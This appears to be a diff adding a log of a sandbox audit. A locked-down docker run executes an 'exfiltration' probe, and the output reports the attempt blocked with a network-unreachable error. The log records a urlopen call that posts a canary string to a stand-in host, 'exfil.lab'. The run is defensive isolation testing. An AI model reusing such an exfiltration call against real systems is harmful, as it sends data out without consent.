@@ -1,0 +1,67 @@
+canary (metadata only): LOGIX_CANARY_aef092bb0d4c7ad5
+argv:
+[
+  "docker.exe",
+  "--context",
+  "desktop-linux",
+  "run",
+  "--rm",
+  "--name",
+  "day24-audit-peer-76705593",
+  "--pull",
+  "never",
+  "--network",
+  "none",
+  "--add-host",
+  "exfil.lab:172.20.0.2",
+  "--read-only",
+  "--mount",
+  "type=bind,source=E:\\.tmp\\day24-docker-ping-audit-s142osoc,target=/lab,readonly",
+  "--tmpfs",
+  "/lab/workspace:rw,nosuid,nodev,noexec,size=64m,mode=1777",
+  "--pids-limit",
+  "128",
+  "--memory",
+  "512m",
+  "--memory-swap",
+  "512m",
+  "--cpus",
+  "1",
+  "--cap-drop",
+  "ALL",
+  "--security-opt",
+  "no-new-privileges",
+  "--user",
+  "65534:65534",
+  "--workdir",
+  "/lab",
+  "--env",
+  "D24_OUTSIDE=/lab/outside-link-fixture.txt",
+  "--env",
+  "D24_FILL_PATH=/lab/workspace/d24_fill.bin",
+  "sha256:4165118ed569aff9dbd11d5518199e5379d93bf5bf1cdda62eb13593cf66fb68",
+  "timeout",
+  "15s",
+  "python3",
+  "-B",
+  "check-probe.py",
+  "exfiltration"
+]
+exit: 0
+stdout:
+{
+  "exfiltration": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)",
+        "type": "URLError",
+        "errno": 101,
+        "name": "ENETUNREACH",
+        "http_code": null,
+        "message": "<urlopen error [Errno 101] Network is unreachable>"
+      }
+    ]
+  }
+}
+stderr:
